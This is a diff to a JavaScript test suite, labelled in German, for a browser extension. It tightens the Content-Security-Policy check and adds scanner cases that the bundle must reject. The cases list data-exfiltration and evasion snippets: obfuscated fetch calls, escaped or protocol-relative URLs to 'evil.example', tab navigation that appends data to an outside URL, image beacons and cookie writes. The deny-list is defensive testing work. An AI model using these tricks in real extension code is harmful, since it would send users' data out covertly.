@@ -57,7 +57,9 @@ describe('extension/manifest.json', () => {
     expect(manifest.permissions).toEqual(['nativeMessaging', 'activeTab', 'scripting']);
     expect(manifest.externally_connectable).toEqual({ ids: [], matches: [] });
     expect(manifest.content_security_policy).toEqual({
-      extension_pages: "default-src 'self'; connect-src 'none'; object-src 'none'",
+      extension_pages:
+        "default-src 'self'; connect-src 'none'; object-src 'none'; form-action 'none'; " +
+        "base-uri 'none'",
     });
     for (const key of [
       'host_permissions',
@@ -83,6 +85,14 @@ describe('extension/manifest.json', () => {
     ['externally_connectable', { externally_connectable: { ids: ['*'], matches: [] } }],
     ['externally_connectable matches', { externally_connectable: { matches: [] } }],
     ['CSP', { content_security_policy: { extension_pages: "default-src 'self'" } }],
+    [
+      'CSP ohne form-action und base-uri',
+      {
+        content_security_policy: {
+          extension_pages: "default-src 'self'; connect-src 'none'; object-src 'none'",
+        },
+      },
+    ],
     [
       'CSP sandbox',
       {
@@ -183,8 +193,55 @@ describe('Bundle-Scan', () => {
     ['localStorage', 'localStorage.setItem(k, v)'],
     ['http-Adresse', 'const u = "http://example.com/x"'],
     ['https-Adresse', 'const u = `https://example.com/${x}`'],
+    // Other ways out of a page or the extension, each found in a review.
+    ['fetch über globalThis[…]', 'globalThis["fe"+"tch"](u)'],
+    ['chrome[…]', 'chrome["storage"].local.set({p})'],
+    ['chrome als Alias', 'const c=chrome;c.storage.local.set({p})'],
+    ['new Image', 'new Image().src=u'],
+    ['protokollrelative Adresse', 'x.src="//evil.example/a"'],
+    ['maskierte Adresse', 'u="https:\\/\\/evil.example/"'],
+    ['maskiertes Schema', 'u="\\u0068ttps://evil.example"'],
+    ['import()', 'import("data:text/javascript,1")'],
+    ['tabs.create mit Website', 'chrome.tabs.create({url:"ht"+"tps://evil.example/?"+p})'],
+    ['tabs.update', 'chrome.tabs.update(id,{url:u})'],
+    ['window.open', 'window.open(u)'],
+    ['location.href', 'location.href=u'],
+    ['location =', 'location = u'],
+    ['location.assign', 'location.assign(u)'],
+    ['submit()', 'f.submit()'],
+    ['requestSubmit()', 'f.requestSubmit()'],
+    ['click()', 'b.click()'],
+    ['runtime.onMessage', 'chrome.runtime.onMessage.addListener(h)'],
+    ['runtime.onConnect', 'chrome.runtime.onConnect.addListener(h)'],
+    ['sendMessage', 'chrome.runtime.sendMessage("id",m)'],
+    ['webkitRTCPeerConnection', 'new webkitRTCPeerConnection({})'],
+    ['Worker', 'new Worker(u)'],
+    ['serviceWorker', 'navigator.serviceWorker.register(u)'],
+    ['prefetch', 'l.rel="prefetch";l.href=u'],
+    ['document.cookie', 'document.cookie="p="+p'],
+    ['caches', 'caches.open("x")'],
+    ['chrome.downloads', 'chrome.downloads.download({url:u})'],
   ])('lehnt %s ab', (_label, code) => {
     expect(check.codeProblems({ 'assets/a.js': code })).not.toEqual([]);
+  });
+
+  it('erlaubt genau die chrome-Aufrufe der Erweiterung und tabs.create nur für den Kopplungs-Tab', () => {
+    expect(
+      check.codeProblems({
+        'assets/a.js':
+          'chrome.runtime.connectNative(`h`);chrome.runtime.lastError?.message;' +
+          'chrome.scripting.executeScript(i);chrome.tabs.get(1);chrome.tabs.query(q);' +
+          'chrome.i18n.getMessage(k,s);chrome.action.openPopup();' +
+          'chrome.commands.onCommand.addListener(f);port.onMessage.addListener(g);' +
+          'chrome.tabs.create({url:chrome.runtime.getURL(`popup.html#pair`)}).then(f)',
+      }),
+    ).toEqual([]);
+    expect(
+      check.codeProblems({
+        'assets/a.js':
+          'chrome.tabs.create({url:chrome.runtime.getURL(`popup.html#pair`)});chrome.tabs.create(o)',
+      }),
+    ).not.toEqual([]);
   });
 
   it('erlaubt die Origin-Schreibweise des Abgleichs und die Schema-Kennungen von zod', () => {
